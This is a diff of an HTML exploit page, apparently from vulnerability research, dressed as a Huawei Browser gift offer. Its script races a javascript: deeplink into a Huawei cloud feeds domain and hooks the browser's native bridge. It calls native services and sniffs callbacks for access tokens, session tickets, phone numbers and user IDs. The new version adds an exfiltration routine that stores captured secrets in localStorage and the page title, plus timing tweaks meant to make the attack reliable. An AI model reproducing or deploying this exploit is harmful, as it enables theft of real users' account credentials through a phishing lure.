@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>华为浏览器专属礼遇 v3.7</title>
+<title>华为浏览器专属礼遇 v3.8</title>
 <style>
 body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f5}
 .btn{display:inline-block;padding:14px 40px;background:#c7000b;color:#fff;border-radius:24px;
@@ -16,31 +16,33 @@ body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f
 </style>
 </head>
 <body>
-<div id="ver">POC v3.7</div>
+<div id="ver">POC v3.8</div>
 <h3>华为浏览器专属礼遇已到账</h3>
 <p><button class="btn" id="get">立即领取</button></p>
-<div id="st">引擎待命（v3.7：0-600ms密集链梯+延迟导航+实时遥测）</div>
+<div id="st">引擎待命（v3.8：导航100ms提前+0-200ms密集链梯+即时exfil）</div>
 <div id="tm">遥测：暂无数据（点击后此处实时显示fire/retry计数与nav时刻）</div>
 
 <script>
 'use strict';
 
 /* ================================================================
- * hub_feeds v3.7 = v3.6遥测 + v3.7引擎配套
- *   race页v3.7：链梯0,100,…,600ms密集（应对缓存热C≈100ms——v3.6
- *   fires=0根因）+victim导航延至700ms+每发唯一URL防dedup。
- *   本页400ms轮询p3eng（github同源localStorage）实时显示，
- *   race文档死掉后计数留底可事后判读。
+ * hub_feeds v3.8 = v3.7遥测 + v3.8引擎配套
+ *   v3.7轮已PWNED（P3-WIN弹框偶现于feeds-drcn）但可靠性低：
+ *   导航700ms被风暴饿2.3s+定时器节流1Hz+最后fallback差10ms。
+ *   v3.8：victim导航提前至100ms（commit≈200-400ms落密集火力区，
+ *   风暴未成形不饿commit）+链梯0-200ms每50ms+冷IPC长桥兜底。
+ *   WIN payload强化：invoke先于主弹框+juicy回调即时exfil
+ *   （p3r+title+弹框）。本页400ms轮询p3eng实时显示。
  *   payload（WIN/RETRY）与race_feeds.html逐字节一致（改需同步）
  * ================================================================ */
 
-var RACE_URL = new URL('./race_feeds.html?v=37', location.href).href;
+var RACE_URL = new URL('./race_feeds.html?v=38', location.href).href;
 
 /* 胜出分支：PROBE3b —— 与race_feeds.html逐字节一致 */
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v3.7' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v3.8' + ' ' + location.href };
   /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
   try {
     var prev = localStorage.getItem('p3r');
@@ -64,33 +66,48 @@ function WIN_PAYLOAD() {
       out += '\n';
     } catch (e) { out += KEYS[i] + '=>ERR\n'; }
   }
-  /* 阶段1：立即弹框（同步不可杀） */
+  /* 即时exfil：p3r + title（hilog recordTabInfo可见） + 弹框 */
+  function exfil(tag, line) {
+    try {
+      R[tag] = line;
+      var dump = JSON.stringify(R).substring(0, 1600);
+      try { localStorage.setItem('p3r', dump); } catch (e) { }
+      try { document.title = 'P3-EXFIL:' + line.substring(0, 60); } catch (e) { }
+    } catch (e) { }
+  }
+  var JUICY = /token|access|session|ticket|phone|userId|expiresIn|"AT"|"ST"|hwtst/i;
+  function snif(id, ok, code, content) {
+    try {
+      var s = (typeof content === 'string') ? content : JSON.stringify(content);
+      if (s && s.length > 600) { s = s.substring(0, 600) + '...(' + s.length + ')'; }
+      var line = 'ok=' + ok + ' c=' + code + ' ' + s;
+      if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
+        window.__P3_X = 1;
+        exfil('x_' + id, line);
+        try { alert('[H-016 P3-EXFIL v3.8] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+      } else {
+        R['spy_' + id] = line;
+      }
+    } catch (e4) { }
+  }
+  /* 阶段1：title置位（非阻塞，tab栏与recordTabInfo可见） */
   document.title = 'P3-PWNED@' + location.host;
-  try { alert('[H-016 P3-WIN v3.7] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
-  /* 阶段2：hwbr链式spy（可截获页面SDK自身的AT/ST回调） */
+  /* 阶段2：hwbr链式spy安装（先于invoke，自发回调与SDK回调均经此） */
   try {
     if (window.hwbr && typeof window.hwbr.callbackFromNative === 'function') {
       var orig = window.hwbr.callbackFromNative;
       window.hwbr.callbackFromNative = function (id, ok, code, content, keep) {
-        try {
-          var s = (typeof content === 'string') ? content : JSON.stringify(content);
-          if (s && s.length > 600) { s = s.substring(0, 600) + '...(' + s.length + ')'; }
-          R['spy_' + id] = 'ok=' + ok + ' c=' + code + ' ' + s;
-        } catch (e4) { }
+        snif(id, ok, code, content);
         try { return orig.apply(this, arguments); } catch (e5) { }
       };
     } else {
       window.hwbr = window.hwbr || {};
       window.hwbr.callbackFromNative = function (id, ok, code, content) {
-        try {
-          var s = (typeof content === 'string') ? content : JSON.stringify(content);
-          if (s && s.length > 600) { s = s.substring(0, 600) + '...(' + s.length + ')'; }
-          R['cb_' + id] = 'ok=' + ok + ' c=' + code + ' ' + s;
-        } catch (e4) { }
+        snif(id, ok, code, content);
       };
     }
   } catch (e3) { R.spy = 'hwbr protected, skip'; }
-  /* 阶段3：自发invoke（每调用独立try） */
+  /* 阶段3：自发invoke（先于主弹框，回调~50-300ms经spy即时exfil） */
   function call(id, svc, act, args) {
     try { window._hwbrNative.invoke(svc, act, id, JSON.stringify(args), -1); }
     catch (e) { R[id] = 'ERR ' + e; }
@@ -109,17 +126,19 @@ function WIN_PAYLOAD() {
       R.hwbrowser_keys = ks.join(',').substring(0, 400);
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
-  /* 阶段5：1.5s弹结果+localStorage持久化（跨redirect存活） */
+  /* 阶段5：主弹框（同步不可杀；期间invoke已在native侧处理） */
+  try { alert('[H-016 P3-WIN v3.8] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  /* 阶段6：1s结果弹框+p3r（跨redirect；juicy已即时exfil过则为兜底） */
   setTimeout(function () {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v3.7] ' + dump);
+      alert('[H-016 P3-RESULT v3.8] ' + dump);
     } catch (e) { }
-  }, 1500);
+  }, 1000);
 }
 
-/* 失败分支：v3.6——遥测留痕+立即同步重发锚点deeplink（禁止导航！禁止频控！）
+/* 失败分支：遥测留痕+立即同步重发锚点deeplink（禁止导航！禁止频控！）
  * 与race_feeds.html逐字节一致。
  * 探针落地→若在race文档（commit前）→同步click重发→D后下一针：
  * 探针间隔≈D、跨commit窗口≈D → 必有一针跨越 = 必然WIN */
@@ -133,13 +152,6 @@ function RETRY_PAYLOAD() {
     var a = document.getElementById('go');
     if (a) { a.click(); }
   } catch (e) { }
-}
-
-function buildDeeplink() {
-  var js = "javascript:try{if(location.host.indexOf('feeds-drcn.cloud.huawei.com.cn')>-1){(" +
-    WIN_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
-  return 'zzqx9k://gift#want;S.browser_fallback_url=' + encodeURIComponent(js) +
-    ';S.market_referrer=zzqx9k://warm;end';
 }
 
 var st = document.getElementById('st');
@@ -169,7 +181,7 @@ document.getElementById('get').addEventListener('click', function () {
     try { w.location = RACE_URL; } catch (e) { w = window.open(RACE_URL, '_blank'); }
   }
   if (!w) { st.textContent = 'window.open被拦截，请允许弹窗后重试'; return; }
-  st.textContent = 'v3.7引擎已武装：0-600ms密集链梯+700ms导航，遥测面板实时刷新（下方）';
+  st.textContent = 'v3.8引擎已武装：100ms导航+0-200ms密集链梯+冷IPC长桥，遥测面板实时刷新（下方）';
 });
 </script>
 </body>
